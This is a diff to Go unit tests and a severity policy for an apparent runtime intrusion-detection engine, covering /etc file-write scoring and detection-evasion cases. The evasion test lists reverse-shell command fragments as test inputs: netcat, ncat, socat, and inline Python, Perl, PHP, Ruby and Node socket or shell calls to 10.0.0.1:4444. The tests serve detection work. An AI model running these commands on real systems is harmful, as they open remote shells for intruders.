@@ -25,6 +25,7 @@ severity_scores:
   bash_spawn: 70
   file_write_etc: 60
   nmap_scan: 85
+  network_tool: 85
   default: 20
 
 context_scores:
@@ -319,25 +320,75 @@ func TestEngine_FileWriteEtc(t *testing.T) {
 		t.Fatal(err)
 	}
 
-	// Kprobe targeting /etc/ must match file_write_etc (severity 60).
-	kprobeEv := makeEvent("/bin/touch", "/etc/shadow", "database", collector.EventTypeKprobe)
-	kprobeScore := engine.Calculate(kprobeEv, validator.ClassNormal)
-	if kprobeScore.SeverityScore != 60 {
-		t.Errorf("expected severity 60 for kprobe /etc/, got %.0f", kprobeScore.SeverityScore)
+	fileEv := func(bin, path string, write bool, typ collector.EventType) *collector.SecurityEvent {
+		ev := makeEvent(bin, path, "database", typ)
+		ev.FilePath = path
+		ev.FileWrite = write
+		return ev
 	}
-
-	// FileAccess targeting /etc/ must match file_write_etc (severity 60).
-	faEv := makeEvent("/bin/vi", "/etc/passwd", "database", collector.EventTypeFileAccess)
-	faScore := engine.Calculate(faEv, validator.ClassNormal)
-	if faScore.SeverityScore != 60 {
-		t.Errorf("expected severity 60 for file_access /etc/, got %.0f", faScore.SeverityScore)
+	cases := []struct {
+		name string
+		ev   *collector.SecurityEvent
+		want float64
+	}{
+		{"kprobe write /etc", fileEv("/bin/touch", "/etc/shadow", true, collector.EventTypeKprobe), 60},
+		{"file_access write /etc", fileEv("/bin/vi", "/etc/passwd", true, collector.EventTypeFileAccess), 60},
+		// Container start and kubectl exec read these; reads must not score.
+		{"kprobe read /etc/localtime", fileEv("/app/server", "/etc/localtime", false, collector.EventTypeKprobe), 20},
+		{"kprobe read ld.so.cache", fileEv("/usr/bin/runc", "/etc/ld.so.cache", false, collector.EventTypeKprobe), 20},
+		{"kprobe write outside /etc", fileEv("/bin/touch", "/tmp/etc/x", true, collector.EventTypeKprobe), 20},
+		// A shell's file event is not a shell spawn.
+		{"kprobe by shell", fileEv("/bin/sh", "", false, collector.EventTypeKprobe), 20},
+		// /etc/ in a process cmdline is not a file write.
+		{"process args mention /etc", func() *collector.SecurityEvent {
+			ev := makeEvent("/app/server", "--config /etc/app.yaml", "database", collector.EventTypeKprobe)
+			return ev
+		}(), 20},
+		{"execve cat /etc/hosts", makeEvent("/bin/cat", "/etc/hosts", "database", collector.EventTypeExecve), 20},
 	}
+	for _, tc := range cases {
+		if got := engine.Calculate(tc.ev, validator.ClassAnomalous).SeverityScore; got != tc.want {
+			t.Errorf("%s: severity = %.0f, want %.0f", tc.name, got, tc.want)
+		}
+	}
+}
 
-	// Execve with /etc/ argument must NOT match file_write_etc (falls back to default 20).
-	execEv := makeEvent("/bin/cat", "/etc/hosts", "database", collector.EventTypeExecve)
-	execScore := engine.Calculate(execEv, validator.ClassNormal)
-	if execScore.SeverityScore != 20 {
-		t.Errorf("expected default severity 20 for execve /etc/, got %.0f", execScore.SeverityScore)
+// TestEngine_EvasionCases covers commands that bypassed detection in the
+// 2026-12-13 live run on the dev cluster.
+func TestEngine_EvasionCases(t *testing.T) {
+	engine, err := NewEngine(writePolicy(t), zap.NewNop())
+	if err != nil {
+		t.Fatal(err)
+	}
+	cases := []struct {
+		bin, args string
+		want      float64
+	}{
+		{"/usr/bin/nc", "10.91.128.10 4444", 85},
+		{"/usr/bin/nc", "-e /bin/sh 10.0.0.1 4444", 100},
+		{"/usr/bin/nc", "-nve /bin/sh 10.0.0.1 4444", 100},
+		{"/usr/bin/ncat", "--sh-exec /bin/sh 10.0.0.1 4444", 100},
+		{"/usr/bin/socat", "tcp:10.0.0.1:4444 exec:/bin/sh", 100},
+		{"/usr/bin/socat", "- tcp:10.0.0.1:4444", 85},
+		{"/usr/bin/telnet", "10.0.0.1 4444", 85},
+		{"/bin/ash", "", 70},
+		{"/bin/busybox", "sh -c id", 70},
+		{"/bin/busybox", "ls /", 20},
+		{"/usr/bin/python3", `-c import socket,os,pty;s=socket.socket();s.connect(("10.0.0.1",4444))`, 100},
+		{"/usr/bin/perl", `-e use Socket;socket(S,PF_INET,SOCK_STREAM,0)`, 100},
+		{"/usr/bin/php", `-r $s=fsockopen("10.0.0.1",4444);`, 100},
+		{"/usr/bin/ruby", `-rsocket -e f=TCPSocket.open("10.0.0.1",4444)`, 100},
+		{"/usr/bin/node", `-e require('child_process').exec('sh')`, 100},
+		// Running a script is not an inline reverse shell.
+		{"/usr/bin/python3", "socket_server.py", 20},
+		{"/usr/bin/python3", "-m http.server", 20},
+		{"/usr/local/bin/sync_tool", "-e", 20},
+	}
+	for _, tc := range cases {
+		ev := makeEvent(tc.bin, tc.args, "frontend", collector.EventTypeExecve)
+		if got := engine.Calculate(ev, validator.ClassAnomalous).SeverityScore; got != tc.want {
+			t.Errorf("%s %s: severity = %.0f, want %.0f", tc.bin, tc.args, got, tc.want)
+		}
 	}
 }
 
